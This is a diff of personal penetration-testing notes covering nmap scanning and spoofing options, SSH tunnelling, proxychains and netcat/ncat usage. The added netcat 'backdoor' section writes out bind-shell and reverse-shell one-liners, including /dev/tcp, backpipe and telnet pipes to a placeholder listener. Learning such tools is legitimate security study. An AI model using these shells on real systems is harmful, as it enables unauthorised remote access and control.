@@ -1,26 +1,25 @@
 -+-+-+-+-+-+ nmap -+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+
-sudo nmap -sS 192.168.1.2     #DEFAULT SCAN dont need to add -sS . half handshake SYN SYNACK
-sudo nmap -sS -v 192.168.1.2  #verbose mode
-sudo nmap -sT 192.168.1.2     #full handshake SYN SYNACK ACK
-sudo nmap -sL 192.168.1.0/24  #list devices on network
+sudo nmap -sS {targetip}     #tcp syn scan: half handshake SYN SYNACK. default scan -sS not needed
+sudo nmap -sT -v {targetip}  #tcp connect scan: full handshake SYN SYNACK ACK. verbose
+sudo nmap -sU {targetip}     #udp port scan
+sudo nmap scanme.nmap.org    #scan url
 
-sudo nmap -sn 192.168.1.0/24  #find active hosts. ping: ICMP echo. -sP is the same
-sudo nmap -sV 192.168.1.2     #identify running sevices
+sudo nmap -sL {targetnetwork/24}  #list devices on network
+sudo nmap -sn {targetnetwork/24}  #ping scan: ICMP echo. host discovery. -sP is the same
+sudo nmap -Pn {targetip}          #port scan without host discovery. if ping is blocked
 
-sudo nmap -O 192.168.1.2      #guess the operating system
-sudo nmap -A 192.168.1.2      #agressive scan
-
-sudo nmap scanme.nmap.org     #scan a domain
-sudo nmap -p- localhost       #selfscan
+sudo nmap -sV {targetip}  #identify running services
+sudo nmap -sC {targetip}  #identify running services then use default scipts on them
+sudo nmap -O {targetip}   #guess the operating system
+sudo nmap -A {targetip}   #agressive scan
 
 # by default nmap scans 1000 most common ports
-sudo nmap -p22 192.168.1.2       #scan a specific port
-sudo nmap -p1-65535 192.168.1.2  #scan the whole port range. -p- scan all ports
+sudo nmap -p- localhost        #selfscan all ports. -p1-65535
+sudo nmap -p{port} {targetip}  #scan a specific port
 
 sudo nmap -sL 192.168.1.2-6 --exclude 192.168.1.4  #scan range of ips + exclusion
-sudo nmap -sL 192.168.1.0/24 -oN list.txt  #writes the output to a file, -oX provides xml output
-sudo nmap -sL 192.168.1.0/24 > list.txt    #writes the output to a file
-sudo nmap -sL list.txt                     #reads ip adresses from file
+sudo nmap -sL 192.168.1.0/24 --exclude 192.168.1.4 > list.txt  #writes the output to a file
+sudo nmap -iL {hosts.txt} -oN {output.txt}  #targets from file. results to file. -oX provides xml output
 
 # filtered   : nmap cant tell if open or closed its been behind some kind of firewall
 # unfiltered : acessable but again nmap cant determine if open
@@ -41,6 +40,9 @@ nmap -n -Pn -p 445 --data-length 24  #adds random data to th scan packets; break
 nmap {ip} -D {spoofip1},{spoofip2},{spoofip3}  #ip spoof
 nmap {ip} --spoof-mac {macaddress}             #mac spoof
 
+-+-+-+-+-+-+ proxy +-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+
+# help: https://www.youtube.com/watch?v=aKm3ZjNlH2E
+
 # to-do: set up proxychains
 # ssh into a box from there proxy into a http box and traffic goes through there
 /etc/proxychains4.conf
@@ -60,29 +62,70 @@ ssh -v -N -L {my port 8080}:{targetip}:{target port 8080} {user}@{ip}
 sudo ssh -v -N -R {my 443?}:localhost:{ssh servers 443?} {user}@{ip}
 #when the ssh server gets traffic on 443port it redirectts it to my local machines 443
 
-# help: https://www.youtube.com/watch?v=aKm3ZjNlH2E
-# to-do: metasploit
+-+-+-+-+-+-+ netcat -+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+
+# netcat aka nc is the old program; ncat packaged with nmap is new with more features
+# connects one machines standard input to the other machines standard output
+# all traffic is without encryption!
+# to-do: ncat can use ssl to encrypt connections
 
--+-+-+-+-+-+ netcat ncat nc -+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+
 # chat
 nc -l -p {port}         #listener side
 nc {listenerip} {port}  #client side
 
+# chat with ncat multi user
+ncat -l -p 1337 -m 40 -k --chat  #chat on port 1337 max 40 participants
+nc 127.0.0.1 1337  #listening computer can connect to the chat on localhost
+nc {listenerip} {port}  #clients connect. nc ncat
+
 # filetransfer
-receiver listens
-  host2: ncat -l > outputfile
-  host1: ncat --send-only host2 < inputfile
-sender listens
-  host1: ncat -l --send-only < inputfile
-  host2: ncat host1 > outputfile
+# serve a file
+nc -l -p {port} > /home/user1/file.txt
+nc {listenerip} {port} < /home/user1/Downloads/file.txt
+# listen for a file
+nc -l -p {port} < /etc/file.conf
+nc {listenerip} {port} > /home/user1/fileconf.txt
 
-# portscan + bannergrab NOT STEALTHY!
-nc {targetip} {targetport}
+# filetransfer with ncat
+# if no port number specified 31337 is used
+# serve a file
+ncat -l --send-only < file.txt
+ncat {listenerip} > file.txt
+# listen for a file
+ncat -l > file.txt
+ncat --send-only {listenerip} < file.txt
+# filetransfer through an intermediary
+ncat -l --broker
+ncat {brokerip} > file.txt              #listen for a file
+ncat --send-only {brokerip} < file.txt  #serve a file
 
-# remote script execution
-nc -l -p {port} -e /bin/bash  #nc does not have the -e use ncat instead
+# backdoor. remote script execution
+# if nc does not allow -e use the ncat command
+nc -l -p {port} -e /bin/sh
+nc {listenerip} {port}
+# on windows
+nc64.exe -l -p {port} -e cmd.exe
 
-# quick webserver for a single file.html to a browser
+# backdoor. target does not have netcat installed
+nc -l -n -vv -p 8080
+/bin/bash -i > /dev/tcp/{listenerip}/8080 0<&1 2>&1
+OR
+mknod backpipe p && telnet {listenerip} 8080 0<backpipe | /bin/bash 1>backpipe  #command not found errors can occur but the connection is good
+
+# backdoor. one more fun method
+nc -l -n -vv -p 8080  AND  nc -l -n -vv -p 8888  #another listener port
+telnet {listenerip} 8080 | /bin/bash | telnet {listenerip} 8888
+# on 8080 side you issue the command; on 8888 side you get the output
+
+# serve script to client machines
+# listen on port 1337; allow 40 connections; -k keep alive; run test.sh program
+ncat -l -p 1337 -m 40 -k -e ./test.sh
+
+# webserver. serve a single html file
 { echo -ne "HTTP/1.0 200 OK\r\n\r\n"; cat file.html; } | nc -l -p 8080
-#help: https://jameshfisher.com/2018/12/31/how-to-make-a-webserver-with-netcat-nc/
+# help: https://jameshfisher.com/2018/12/31/how-to-make-a-webserver-with-netcat-nc/
+
+# port scanning
+nc -n -v -w 2 -z {targetip} {portrange}  #example port range 1-1000
+printf "GET / HTTP/1.0/r/n/r/n" | nc {targetip} 80 | head  #see webserver version
+nc {targetip} 22  #see ssh version on target system 
 
